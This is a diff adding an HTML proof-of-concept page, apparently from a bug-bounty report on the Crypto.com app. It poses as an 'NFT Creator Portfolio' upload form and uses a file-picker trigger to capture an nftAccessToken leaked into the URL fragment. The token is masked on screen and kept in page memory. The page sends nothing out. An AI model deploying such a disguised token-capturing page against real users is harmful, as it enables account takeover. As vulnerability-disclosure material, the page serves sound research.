@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>NFT Creator Portfolio</title>
+<style>
+  body { font-family: system-ui, sans-serif; margin: 24px; background: #0b1426; color: #e8edf5; }
+  .card { background: #13213d; border-radius: 12px; padding: 20px; max-width: 480px; }
+  label { display: block; margin: 16px 0 8px; }
+  #result { margin-top: 20px; padding: 12px; border-radius: 8px; background: #1d2f52; word-break: break-all; font-family: monospace; font-size: 13px; }
+  .hit { color: #4ade80; font-weight: 600; }
+  .miss { color: #94a3b8; }
+</style>
+</head>
+<body>
+<div class="card">
+  <h2>Upload your artwork</h2>
+  <p>Select an image to preview it in the portfolio.</p>
+  <label for="f">Image</label>
+  <!-- Opening the system file picker stops/restarts the NFT WebView fragment, which makes the app reload this URL with #nftAccessToken= -->
+  <input id="f" type="file" accept="image/*">
+  <div id="result" class="miss">Waiting...</div>
+</div>
+<script>
+  // Security research PoC (Crypto.com HackerOne program). Runs only on the researcher's own device and account.
+  // It reads the token from the URL fragment and shows a masked version on the page. It sends nothing anywhere.
+  function check(trigger) {
+    var out = document.getElementById('result');
+    var h = location.hash || '';
+    var m = h.match(/nftAccessToken=([^&]+)/);
+    var info = 'trigger: ' + trigger + '\norigin: ' + location.origin + '\ntime: ' + new Date().toISOString() + '\nUA: ' + navigator.userAgent + '\n';
+    if (m && m[1]) {
+      var t = decodeURIComponent(m[1]);
+      out.className = 'hit';
+      out.textContent = info + '\nnftAccessToken RECEIVED on attacker origin.\nlength: ' + t.length +
+        '\nmasked: ' + t.slice(0, 8) + '...' + t.slice(-6);
+      // Keep the full value only in this page's memory, so the researcher can copy it for the read-only proof query.
+      window.__leakedToken = t;
+      console.log('[PoC] nftAccessToken received, length ' + t.length);
+    } else {
+      out.className = 'miss';
+      out.textContent = info + '\nNo token in URL yet. Pick an image (or switch apps and come back).';
+    }
+  }
+  window.addEventListener('load', function () { check('load'); });
+  window.addEventListener('hashchange', function () { check('hashchange'); });
+  window.addEventListener('pageshow', function () { check('pageshow'); });
+</script>
+</body>
+</html>
